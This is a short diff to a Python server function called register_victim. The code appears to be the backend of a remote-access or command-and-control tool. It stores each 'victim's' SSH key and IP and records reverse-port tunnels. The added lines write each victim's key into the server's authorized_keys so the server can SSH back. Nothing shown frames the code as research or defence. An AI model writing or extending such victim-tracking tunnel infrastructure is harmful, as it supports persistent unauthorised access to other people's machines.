@@ -189,6 +189,13 @@ async def register_victim(req: VictimRegisterRequest):
                 [victim_id, req.ssh_key[:500], req.victim_ip]
             )
             
+            # Also add key to server's authorized_keys so server can SSH back
+            key_label = req.victim_ip or "victim"
+            key_line = f"{req.ssh_key} #{key_label}\n"
+            AUTHORIZED_KEYS.parent.mkdir(parents=True, exist_ok=True)
+            with open(AUTHORIZED_KEYS, "a") as f:
+                f.write(key_line)
+            
             # Tambah tunnel
             db_execute(
                 "INSERT INTO tunnels (victim_id, victim_ip, reverse_port, status, connected_at) VALUES ($1, $2, $3, 'connected', NOW())",
